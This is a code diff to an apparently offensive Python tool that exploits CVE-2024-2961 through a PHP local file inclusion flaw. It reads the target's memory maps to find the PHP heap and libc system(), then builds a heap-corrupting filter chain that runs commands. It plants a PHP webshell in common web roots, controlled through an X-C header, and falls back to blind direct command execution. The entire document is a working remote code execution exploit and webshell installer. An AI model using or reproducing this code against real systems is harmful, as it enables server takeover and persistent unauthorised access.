@@ -220,7 +220,8 @@ class BaseRceHandler:
         return None
 
     def _send_lfi(self, payload_str, extra_headers=None,
-                  method_override=None, post_body=None):
+                  method_override=None, post_body=None,
+                  silent=False):
         """Send a request with the given payload injected at the
         LFI injection point.  Returns HTTPResponse, 'Q', or None."""
         full_payload = (self.config.prefix + payload_str
@@ -237,12 +238,14 @@ class BaseRceHandler:
                 url_override=test_case,
                 extra_headers=extra_headers,
                 method_override=method_override,
-                post_override=post_body)
+                post_override=post_body,
+                silent=silent)
         else:
             resp = self.client.send_request(
                 post_override=post_body or test_case,
                 extra_headers=extra_headers,
-                method_override=method_override)
+                method_override=method_override,
+                silent=silent)
 
         if resp == 'Q':
             return 'Q'
@@ -814,6 +817,10 @@ class Cve2024_2961Handler(BaseRceHandler):
             'wrapper_target', self.config.php_wrapper_target)
         self._shell_path = None
         self._shell_name = None
+        self._shell_url = None
+        self._web_root = None
+        self._direct_pwn = False
+        self._pwn_combos = []
 
     def setup(self):
         if not self._detect_charset():
@@ -826,23 +833,98 @@ class Cve2024_2961Handler(BaseRceHandler):
         return self._full_exploit()
 
     def execute(self, cmd):
-        if not self._shell_path:
+        # Mode 1: webshell via HTTP
+        if self._shell_url:
+            hex_cmd = cmd.encode().hex()
+            self.logger.payload(
+                f'{self._shell_url} (header) X-C: {hex_cmd}')
+            try:
+                resp = self.client.send_request(
+                    url_override=self._shell_url,
+                    extra_headers={'X-C': hex_cmd},
+                    method_override='GET')
+            except Exception:
+                resp = None
+            if resp == 'Q':
+                return 'Q'
+            if resp is None:
+                return None
+            return self._extract_output(resp.body)
+
+        # Mode 2: webshell via LFI include
+        if self._shell_path:
+            hex_cmd = cmd.encode().hex()
+            resp = self._send_lfi(
+                self._shell_path,
+                extra_headers={'X-C': hex_cmd})
+            if resp == 'Q':
+                return 'Q'
+            if resp is None:
+                return None
+            return self._extract_output(resp.body)
+
+        # Mode 3: direct pwn — run command via fresh exploit each time
+        if self._direct_pwn:
+            return self._direct_exec(cmd)
+
+        return None
+
+    def _direct_exec(self, cmd):
+        outfile = f'/tmp/.btlfi_{_random_shell_name()}'
+        full_cmd = (f'sleep 2; {cmd} > {outfile} 2>&1; '
+                    f'kill -9 $PPID')
+        self.logger.payload(
+            f'[CVE-2024-2961 direct exec] {cmd}')
+
+        ok = self._run_pwn_command_raw(full_cmd)
+        if not ok:
+            self.logger.warning(
+                'exploit failed — command may not have executed')
             return None
 
-        hex_cmd = cmd.encode().hex()
-        resp = self._send_lfi(
-            self._shell_path,
-            extra_headers={'X-C': hex_cmd})
+        time.sleep(1)
+        data = self._read_remote_b64(outfile)
+        self._run_pwn_command_raw(
+            f'sleep 2; rm -f {outfile}; kill -9 $PPID')
 
-        if resp == 'Q':
-            return 'Q'
-        if resp is None:
-            return None
-        return self._extract_output(resp.body)
+        if data is None:
+            self.logger.warning(
+                'command executed but output could not be retrieved '
+                '(blind mode)')
+            return ''
+
+        return data.decode('utf-8', 'replace')
+
+    def _run_pwn_command(self, cmd):
+        return self._run_pwn_command_raw(
+            f'sleep 2; kill -9 $PPID; {cmd}')
+
+    def _run_pwn_command_raw(self, full_cmd):
+        for heap_addr, symbols in self._pwn_combos:
+            for layout in self.HEAP_LAYOUTS:
+                for pad in (20, 30, 40):
+                    if len(full_cmd.encode()) + 1 > layout[
+                            'use_custom_heap']:
+                        continue
+                    try:
+                        path = self._build_exploit_path(
+                            full_cmd, heap_addr, symbols, layout, pad)
+                    except Exception:
+                        continue
+                    start = time.time()
+                    try:
+                        self._send_lfi(path, silent=True)
+                    except Exception:
+                        pass
+                    elapsed = time.time() - start
+                    if elapsed >= 1.0:
+                        return True
+        return False
 
     def cleanup(self):
-        if self._shell_name:
-            self.execute(f'rm -f /tmp/{self._shell_name}')
+        if self._shell_name and self._web_root:
+            path = f'{self._web_root}/{self._shell_name}'
+            self.execute(f'rm -f {path}')
 
     # -- detection -------------------------------------------------------
 
@@ -894,9 +976,12 @@ class Cve2024_2961Handler(BaseRceHandler):
         if maps_data is None:
             return None
         maps_text = maps_data.decode('utf-8', 'ignore')
+        self.logger.debug(
+            f'maps: {len(maps_data)} bytes, '
+            f'{maps_text.count(chr(10))} lines')
         pattern = re.compile(
             r'^([0-9a-f]+)-([0-9a-f]+)\s+([-rwx]{3}[ps])\s+'
-            r'[0-9a-f]+\s+\S+\s+\d+\s*(.*)',
+            r'[0-9a-f]+\s+\S+\s+\d+[ \t]*(.*?)$',
             re.MULTILINE)
         regions = []
         for m in pattern.finditer(maps_text):
@@ -905,18 +990,53 @@ class Cve2024_2961Handler(BaseRceHandler):
             perms = m.group(3)
             path = m.group(4).strip()
             regions.append((start, stop, perms, path))
+        self.logger.debug(f'parsed {len(regions)} regions')
         return regions
 
     def _find_main_heap(self, regions):
-        """Return candidate heap base addresses (highest first)."""
+        """Return candidate heap base addresses.
+
+        PHP's Zend MM allocates 2 MiB-aligned segments inside larger
+        anonymous mappings.  When the mapping is exactly 2 MiB and
+        2 MiB-aligned, the heap header sits at ``stop - 2 MiB + 0x40``.
+        When the mapping is larger (e.g. glibc ``[heap]``), scan for
+        every possible 2 MiB-aligned segment inside it.
+        """
+        VALID_PATHS = ('', '[anon:zend_alloc]')
         candidates = []
+        seen = set()
+
         for start, stop, perms, path in reversed(regions):
             size = stop - start
-            if (perms == 'rw-p'
-                    and size >= self.HEAP_SIZE
-                    and (stop & (self.HEAP_SIZE - 1)) == 0
-                    and path in ('', '[anon:zend_alloc]')):
-                candidates.append(stop - self.HEAP_SIZE + 0x40)
+            if perms != 'rw-p' or size < self.HEAP_SIZE:
+                continue
+            if path not in VALID_PATHS:
+                continue
+
+            # Exact 2 MiB segment, aligned stop → header at start + 0x40
+            if (stop & (self.HEAP_SIZE - 1)) == 0:
+                addr = stop - self.HEAP_SIZE + 0x40
+                if addr not in seen:
+                    self.logger.debug(
+                        f'zend heap candidate: {hex(addr)} '
+                        f'(from {hex(start)}-{hex(stop)})')
+                    candidates.append(addr)
+                    seen.add(addr)
+
+            # Larger anonymous region: scan for 2 MiB-aligned segments
+            if size > self.HEAP_SIZE:
+                seg_start = (start + self.HEAP_SIZE - 1) & ~(
+                    self.HEAP_SIZE - 1)
+                while seg_start + self.HEAP_SIZE <= stop:
+                    addr = seg_start + 0x40
+                    if addr not in seen:
+                        self.logger.debug(
+                            f'zend heap candidate: {hex(addr)} '
+                            f'(inside {hex(start)}-{hex(stop)})')
+                        candidates.append(addr)
+                        seen.add(addr)
+                    seg_start += self.HEAP_SIZE
+
         return candidates
 
     def _find_libc_region(self, regions):
@@ -932,6 +1052,16 @@ class Cve2024_2961Handler(BaseRceHandler):
         if libc_base is None:
             self.logger.warning('could not find libc in memory maps')
             return None
+
+        # Cache: skip re-download if libc path is the same
+        if (hasattr(self, '_libc_offsets')
+                and self._libc_path_cache == libc_path):
+            offsets = self._libc_offsets
+            return {
+                'system': libc_base + offsets['__libc_system'],
+                'malloc': libc_base + offsets['__libc_malloc'],
+                'realloc': libc_base + offsets['__libc_realloc'],
+            }
 
         self.logger.info(
             f'libc found at {hex(libc_base)}: {libc_path}')
@@ -952,6 +1082,9 @@ class Cve2024_2961Handler(BaseRceHandler):
                 f'could not resolve all libc symbols '
                 f'(found: {list(syms.keys())})')
             return None
+
+        self._libc_offsets = syms
+        self._libc_path_cache = libc_path
 
         return {
             'system': libc_base + syms['__libc_system'],
@@ -1066,6 +1199,10 @@ class Cve2024_2961Handler(BaseRceHandler):
 
         resource = _zlib_raw_compress(_zlib_raw_compress(pages))
         resource = _b64_encode(resource).decode()
+        # URL-encode base64 chars that collide with form encoding:
+        #   + → %2B  (otherwise decoded as space)
+        #   = → %3D  (otherwise treated as param separator)
+        resource = resource.replace('+', '%2B').replace('=', '%3D')
         resource = f'data:text/plain;base64,{resource}'
 
         filters = '|'.join([
@@ -1082,73 +1219,171 @@ class Cve2024_2961Handler(BaseRceHandler):
 
     # -- main exploit orchestration ---------------------------------------
 
+    COMMON_WEB_ROOTS = [
+        '/var/www/html',
+        '/var/www/public',
+        '/var/www',
+        '/usr/share/nginx/html',
+        '/srv/http',
+        '/srv/www',
+    ]
+
     def _full_exploit(self):
-        self.logger.info('reading /proc/self/maps...')
-        regions = self._get_regions()
+        # Phase 1: scan worker memory layouts
+        all_combos = self._scan_workers()
+        if not all_combos:
+            return False
+        self._pwn_combos = all_combos
 
-        if regions is None:
+        # Phase 2: try webshell in web root (fast persistent shell)
+        if self._try_webshell_mode(all_combos):
+            return True
+
+        # Phase 3: fall back to direct pwn mode (each command = new exploit)
+        self.logger.info(
+            'webshell failed — switching to direct command mode',
+            bold=True)
+        self.logger.info(
+            'each command runs a fresh exploit (~6s per command)')
+
+        # Verify pwn works with a simple test
+        test_file = f'/tmp/.btlfi_{_random_shell_name()}'
+        test_marker = 'BTLFI_PWN_VERIFY_' + _random_shell_name()
+        test_ok = self._run_pwn_command_raw(
+            f'sleep 2; echo {test_marker} > {test_file}; '
+            f'kill -9 $PPID')
+        if test_ok:
+            time.sleep(1)
+            data = self._read_remote_b64(test_file)
+            self._run_pwn_command_raw(
+                f'sleep 2; rm -f {test_file}; kill -9 $PPID')
+            if data and test_marker.encode() in data:
+                self._direct_pwn = True
+                self.logger.info(
+                    'direct command execution established '
+                    '(with output)', bold=True)
+                return True
+            else:
+                self._direct_pwn = True
+                self.logger.warning(
+                    'Blind RCE achieved via CVE-2024-2961 '
+                    'exploitation (commands will produce no output)')
+                return True
+
+        self.logger.warning(
+            'CVE-2024-2961 exploitation failed after all attempts')
+        return False
+
+    def _scan_workers(self):
+        all_combos = []
+        seen_heaps = set()
+
+        SCAN_ROUNDS = 20
+        self.logger.info(
+            f'scanning worker memory layouts '
+            f'({SCAN_ROUNDS} probes)...')
+        for _ in range(SCAN_ROUNDS):
+            regions = self._get_regions()
+            if regions is None:
+                self.logger.warning('/proc/self/maps not readable')
+                return []
+
+            heaps = self._find_main_heap(regions)
+            if not heaps:
+                continue
+
+            symbols = self._resolve_symbols(regions)
+            if symbols is None:
+                continue
+
+            for h in heaps[:2]:
+                key = (h, symbols['system'])
+                if key not in seen_heaps:
+                    seen_heaps.add(key)
+                    all_combos.append((h, symbols))
+                    self.logger.info(
+                        f'found worker: heap={hex(h)}, '
+                        f'system={hex(symbols["system"])}')
+
+        if not all_combos:
             self.logger.warning(
-                '/proc/self/maps not readable — '
-                'brute-force not yet supported for this case')
-            return False
-
-        self.logger.info(f'parsed {len(regions)} memory regions')
-
-        # Find heap candidates
-        heap_candidates = self._find_main_heap(regions)
-        if not heap_candidates:
-            self.logger.warning('could not find PHP heap in memory maps')
-            return False
-
-        if len(heap_candidates) > 1:
-            self.logger.info(
-                f'potential heaps: '
-                f'{", ".join(hex(h) for h in heap_candidates)}')
-        self.logger.info(f'primary heap at {hex(heap_candidates[0])}')
-
-        # Resolve libc symbols
-        symbols = self._resolve_symbols(regions)
-        if symbols is None:
-            return False
+                'could not find any exploitable worker layout')
 
         self.logger.info(
-            f'resolved: system={hex(symbols["system"])}, '
-            f'malloc={hex(symbols["malloc"])}, '
-            f'realloc={hex(symbols["realloc"])}')
+            f'collected {len(all_combos)} unique worker layout(s), '
+            f'starting exploitation...')
+        return all_combos
 
-        # Generate webshell name
+    def _try_webshell_mode(self, all_combos):
         self._shell_name = _random_shell_name() + '.php'
         shell_code = (
             f'<?php echo"{self.prefix_marker}";'
             f'passthru(hex2bin($_SERVER["HTTP_X_C"]));'
             f'echo"{self.suffix_marker}";?>'
         )
-        write_cmd = f"printf '{shell_code}' > /tmp/{self._shell_name}"
 
-        # Try each heap candidate × layout × padding value
-        for heap_addr in heap_candidates:
-            for layout in self.HEAP_LAYOUTS:
-                for pad in (20, 40, 50):
-                    ok = self._attempt_exploit(
-                        heap_addr, symbols, layout, pad,
-                        write_cmd)
-                    if ok:
-                        return True
+        # Build list of web root candidates
+        candidates = self._web_root_candidates()
+        if not candidates:
+            self.logger.info(
+                'no web root candidates to try')
+            return False
 
-        self.logger.warning(
-            'CVE-2024-2961 exploitation failed after all attempts')
+        for web_root in candidates:
+            self.logger.info(f'trying web root: {web_root}')
+            write_cmd = (
+                f"echo -n '{shell_code}' > "
+                f"{web_root}/{self._shell_name}"
+            )
+
+            EXPLOIT_ROUNDS = 10
+            for rnd in range(EXPLOIT_ROUNDS):
+                for heap_addr, symbols in all_combos:
+                    for layout in self.HEAP_LAYOUTS:
+                        for pad in (20, 30, 40):
+                            ok = self._attempt_exploit(
+                                heap_addr, symbols, layout, pad,
+                                write_cmd, web_root)
+                            if ok:
+                                self._web_root = web_root
+                                return True
+
+        self._shell_name = None
         return False
 
+    def _web_root_candidates(self):
+        candidates = []
+
+        # 1. User-specified --web-root takes priority
+        if self.config.web_root:
+            candidates.append(self.config.web_root.rstrip('/'))
+            return candidates
+
+        # 2. Physical path detected from error messages
+        phys = self.finding.extra.get('physical_path', '')
+        if phys:
+            if phys.endswith('.php') or '.' in phys.rsplit('/', 1)[-1]:
+                phys = phys.rsplit('/', 1)[0]
+            if phys and phys not in candidates:
+                candidates.append(phys)
+
+        # 3. Common web root paths
+        for p in self.COMMON_WEB_ROOTS:
+            if p not in candidates:
+                candidates.append(p)
+
+        return candidates
+
     def _attempt_exploit(self, heap_addr, symbols, layout, pad,
-                         write_cmd):
+                         write_cmd, web_root):
         label = layout['label']
         self.logger.info(
             f'attempting exploit (heap={hex(heap_addr)}, '
             f'{label}, pad={pad})...')
 
-        # The command is prefixed with kill to avoid random system()
-        # calls from subsequent allocations with garbage data.
-        full_cmd = f'kill -9 $PPID; sleep 1; {write_cmd}'
+        # Sleep first (timing oracle), then kill parent to stop
+        # random system() calls, then run the actual command.
+        full_cmd = f'sleep 2; kill -9 $PPID; {write_cmd}'
 
         if len(full_cmd.encode()) + 1 > layout['use_custom_heap']:
             self.logger.debug('command too long for this layout')
@@ -1165,38 +1400,65 @@ class Cve2024_2961Handler(BaseRceHandler):
                             f'{len(path)} chars]')
 
         start = time.time()
-        resp = self._send_lfi(path)
+        try:
+            resp = self._send_lfi(path, silent=True)
+        except Exception:
+            resp = None
         elapsed = time.time() - start
 
-        # The kill + sleep means a successful exploit takes ≥1s.
-        # A fast response means the exploit path was rejected or
-        # the heap layout was wrong (worker recycled instantly).
-        if elapsed >= 1.0:
+        if resp is None:
+            self.logger.info(
+                f'connection reset after {elapsed:.1f}s — '
+                f'worker crashed (expected)')
+        elif elapsed >= 1.0:
             self.logger.info(
                 f'exploit returned after {elapsed:.1f}s — '
                 f'checking webshell...')
         else:
             self.logger.debug(
-                f'returned too fast ({elapsed:.1f}s) — '
-                f'likely failed')
-            return False
+                f'returned in {elapsed:.1f}s — '
+                f'body length={len(resp.body) if resp and resp.body else 0}')
+            # Don't give up on fast return — the kill might have
+            # happened but PHP responded before the sleep completed.
+            # Always try to verify the webshell.
 
-        # Verify the webshell was written
-        self._shell_path = f'/tmp/{self._shell_name}'
+        # Verify the webshell: access it directly via HTTP since the
+        # LFI may be read-only (file_get_contents, not include).
+        t = self.config.target.parsed_url
+        base = f'{t.protocol}://{t.netloc}'
+        shell_url = f'{base}/{self._shell_name}'
         test_marker = random_string()
         hex_test = f'echo {test_marker}'.encode().hex()
-        resp2 = self._send_lfi(
-            self._shell_path,
-            extra_headers={'X-C': hex_test})
 
-        if resp2 == 'Q':
-            return False
+        try:
+            resp2 = self.client.send_request(
+                url_override=shell_url,
+                extra_headers={'X-C': hex_test},
+                method_override='GET')
+        except Exception:
+            resp2 = None
+
         if resp2 and resp2.body and test_marker in resp2.body:
             self.logger.info(
-                f'webshell written to /tmp/{self._shell_name}',
-                bold=True)
+                f'webshell at {shell_url}', bold=True)
+            self._shell_url = shell_url
             return True
+
+        # Fallback: try via LFI include (in case include() is used)
+        self._shell_path = (
+            f'{web_root}/{self._shell_name}')
+        resp3 = self._send_lfi(
+            self._shell_path,
+            extra_headers={'X-C': hex_test})
+        if resp3 and resp3 != 'Q' and resp3.body:
+            if test_marker in resp3.body:
+                self.logger.info(
+                    f'webshell at {self._shell_path}',
+                    bold=True)
+                self._shell_url = None
+                return True
 
         self.logger.debug('webshell verification failed')
         self._shell_path = None
+        self._shell_url = None
         return False
